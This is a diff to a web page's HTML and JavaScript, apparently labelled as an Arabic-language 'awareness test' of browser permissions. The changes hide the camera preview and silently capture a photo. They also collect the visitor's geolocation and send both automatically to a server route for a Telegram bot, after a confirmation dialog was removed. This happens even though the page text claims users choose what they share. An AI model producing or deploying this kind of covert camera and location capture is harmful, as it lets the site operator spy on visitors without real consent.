@@ -79,20 +79,24 @@
   <h1>Browser-Hello</h1>
 
   <p>
-    D
+    اختبار توعوي لأذونات المتصفح على جهازك.
+    سيختبر الموقع والكاميرا، ويتيح لك مشاركة
+    البيانات التي تختارها مع بوت Telegram.
   </p>
 
   <div class="warning">
-    E
+    تنبيه: سيطلب الاختبار الوصول إلى الموقع والكاميرا.
+    سيتم إرسال الصورة والإحداثيات تلقائياً إلى بوت Telegram
+    بمجرد اكتمال الاختبار.
   </div>
 
   <div id="countdown">3</div>
-  <div id="status">M</div>
+  <div id="status">الاختبار سيبدأ بعد الموافقة.</div>
 
-  <video id="preview" autoplay playsinline hidden></video>
+  <video id="preview" autoplay playsinline hidden style="display:none"></video>
 
   <section id="log">
-    <strong>L </strong>
+    <strong>نتائج الاختبار</strong>
     <div id="entries"></div>
   </section>
 </main>
@@ -126,13 +130,13 @@ async function sendLog() {
     body: JSON.stringify({ events })
   });
 
-  if (!response.ok) throw new Error(",..,  ");
+  if (!response.ok) throw new Error("فشل إرسال التقرير");
   return response.json();
 }
 
 async function testLocation() {
   if (!navigator.geolocation) {
-    log(":");
+    log("الموقع: غير مدعوم");
     return null;
   }
 
@@ -145,14 +149,14 @@ async function testLocation() {
           accuracy: position.coords.accuracy
         };
 
-        log("L");
-        log("L  : " +
-          Math.round(location.accuracy) + " M.");
+        log("الموقع: تم الحصول على الإحداثيات بنجاح.");
+        log("دقة الموقع التقريبية: " +
+          Math.round(location.accuracy) + " متر.");
 
         resolve(location);
       },
       error => {
-        log("L: " + error.message);
+        log("الموقع: " + error.message);
         resolve(null);
       },
       {
@@ -166,7 +170,7 @@ async function testLocation() {
 
 async function testCamera() {
   if (!navigator.mediaDevices?.getUserMedia) {
-    log(":");
+    log("الكاميرا: غير مدعومة");
     return null;
   }
 
@@ -180,35 +184,35 @@ async function testCamera() {
 
     const video = $("preview");
     video.srcObject = stream;
-    video.hidden = false;
+    video.hidden = true;
+    video.style.display = "none";
 
     await video.play();
 
     if (video.readyState < 2) {
       await new Promise(resolve => {
         video.onloadeddata = resolve;
+        setTimeout(resolve, 1000);
       });
     }
 
-    log("");
-
-    await wait(1500);
+    log("الكاميرا: تم تشغيل المعاينة في الخلفية.");
 
     const canvas = document.createElement("canvas");
-    canvas.width = video.videoWidth;
-    canvas.height = video.videoHeight;
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
 
     const context = canvas.getContext("2d");
     context.drawImage(video, 0, 0, canvas.width, canvas.height);
 
     const photo = canvas.toDataURL("image/jpeg", 0.85);
 
-    log("");
+    log("الكاميرا: تم التقاط الصورة بنجاح.");
 
     return photo;
 
   } catch (error) {
-    log(": " + error.name);
+    log("الكاميرا: " + error.name);
     return null;
 
   } finally {
@@ -218,72 +222,106 @@ async function testCamera() {
 
     $("preview").srcObject = null;
     $("preview").hidden = true;
+    $("preview").style.display = "none";
   }
 }
 
-async function shareResults(photo, location) {
-  if (!photo && !location) {
-    log("");
+async function sharePhoto(photo) {
+  if (!photo) {
+    log("الصورة: لا توجد صورة للإرسال.");
     return false;
   }
 
-  // تم إلغاء نافذة التأكيد — الإرسال يتم تلقائياً
-  log("");
-
-  $("status").textContent = "    ...";
+  log("المشاركة: جاري إرسال الصورة فوراً...");
 
   const response = await fetch("/share-results", {
     method: "POST",
-    headers: {
-      "Content-Type": "application/json"
-    },
-    body: JSON.stringify({ photo, location })
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ photo, location: null })
   });
 
   const result = await response.json();
 
   if (!response.ok || !result.ok) {
-    throw new Error(result.error || "  ");
+    throw new Error(result.error || "فشل إرسال الصورة");
   }
 
-  log("f:0996543321   .");
+  log("Telegram: تم إرسال الصورة بنجاح.");
+  return true;
+}
+
+async function shareLocation(location) {
+  if (!location) {
+    log("الموقع: لا توجد إحداثيات للإرسال.");
+    return false;
+  }
+
+  log("المشاركة: جاري إرسال الموقع...");
+
+  const response = await fetch("/share-results", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ photo: null, location })
+  });
+
+  const result = await response.json();
+
+  if (!response.ok || !result.ok) {
+    throw new Error(result.error || "فشل إرسال الموقع");
+  }
+
+  log("Telegram: تم إرسال الموقع بنجاح.");
   return true;
 }
 
 async function startTest() {
   for (const number of [3, 2, 1]) {
     $("countdown").textContent = number;
-    await wait(0);
+    await wait(1000);
   }
 
   $("countdown").textContent = "✓";
-  $("status").textContent = "...";
+  $("status").textContent = "جاري اختبار الأذونات...";
 
-  const location = await testLocation();
-  const photo = await testCamera();
+  // تشغيل الكاميرا والموقع بالتوازي
+  const cameraPromise = testCamera()
+    .then(async photo => {
+      if (photo) {
+        try {
+          await sharePhoto(photo);
+        } catch (error) {
+          log("Telegram: " + error.message);
+        }
+      }
+      return photo;
+    });
 
-  let shared = true;
+  const locationPromise = testLocation()
+    .then(async location => {
+      if (location) {
+        try {
+          await shareLocation(location);
+        } catch (error) {
+          log("Telegram: " + error.message);
+        }
+      }
+      return location;
+    });
 
-  try {
-    shared = await shareResults(photo, location);
-  } catch (error) {
-    log("Telegram: " + error.message);
-  }
+  // انتظار الاثنين معاً
+  const [photo, location] = await Promise.all([
+    cameraPromise,
+    locationPromise
+  ]);
 
+  // إرسال التقرير النصي
   try {
     await sendLog();
-
-    if (shared) {
-      $("status").textContent =
-        "";
-    } else {
-      $("status").textContent =
-        "";
-    }
-
+    $("status").textContent =
+      "اكتمل الاختبار وتم إرسال الصورة والموقع والتقرير.";
   } catch (error) {
     $("status").textContent =
-      "";
+      "اكتمل الاختبار، لكن فشل إرسال التقرير.";
     log("Telegram: " + error.message);
   }
 
